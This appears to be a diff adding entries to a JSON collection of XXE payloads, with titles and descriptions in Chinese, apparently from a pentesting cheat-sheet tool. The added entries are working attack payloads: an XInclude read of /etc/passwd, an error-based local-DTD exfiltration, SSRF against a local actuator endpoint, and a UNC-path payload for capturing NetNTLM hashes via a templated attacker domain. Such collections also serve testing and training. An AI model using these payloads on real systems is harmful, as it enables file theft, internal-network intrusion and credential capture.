@@ -135,6 +135,66 @@
       "vars": [],
       "risk": "low",
       "source": "OWASP XXE Prevention Cheat Sheet"
+    },
+    {
+      "id": "xxe-xinclude",
+      "title": "XInclude 读文件",
+      "category": "协议与扩展",
+      "code": "<foo xmlns:xi=\"http://www.w3.org/2001/XInclude\">\n<xi:include parse=\"text\" href=\"file:///etc/passwd\"/>\n</foo>",
+      "desc": "无法控制 DOCTYPE 或内联实体被禁用时，XInclude 仍可触发文件读取。",
+      "tags": [
+        "xxe",
+        "xinclude"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PortSwigger"
+    },
+    {
+      "id": "xxe-error-based",
+      "title": "本地 DTD 报错回显",
+      "category": "盲打带外",
+      "code": "<?xml version=\"1.0\"?>\n<!DOCTYPE root [\n<!ENTITY % file SYSTEM \"php://filter/convert.base64-encode/resource=/etc/passwd\">\n<!ENTITY % eval \"<!ENTITY &#x25; error SYSTEM 'file:///nonexistent/%file;'>\">\n%eval;\n%error;\n]>\n<root/>",
+      "desc": "把文件内容拼进不存在的路径，解析失败时错误信息会带出内容；适合无回显但有报错的场景。",
+      "tags": [
+        "xxe",
+        "error",
+        "blind"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PortSwigger"
+    },
+    {
+      "id": "xxe-ssrf-internal",
+      "title": "XXE 打内网 HTTP",
+      "category": "协议与扩展",
+      "code": "<?xml version=\"1.0\"?>\n<!DOCTYPE root [<!ENTITY xxe SYSTEM \"http://127.0.0.1:8080/actuator/env\">]>\n<root>&xxe;</root>",
+      "desc": "以 XML 解析器作为 SSRF 客户端访问内网接口，可读取仅本机可达的管理端点。",
+      "tags": [
+        "xxe",
+        "ssrf"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "xxe-windows-unc",
+      "title": "Windows UNC 路径带外",
+      "category": "盲打带外",
+      "code": "<?xml version=\"1.0\"?>\n<!DOCTYPE root [<!ENTITY xxe SYSTEM \"\\\\{{domain}}\\share\\x\">]>\n<root>&xxe;</root>",
+      "desc": "解析器访问 UNC 路径时会发起 SMB 认证，可在监听端捕获 NetNTLM 哈希。",
+      "tags": [
+        "xxe",
+        "windows",
+        "smb"
+      ],
+      "vars": [
+        "domain"
+      ],
+      "risk": "attack",
+      "source": "HackTricks"
     }
   ]
 }
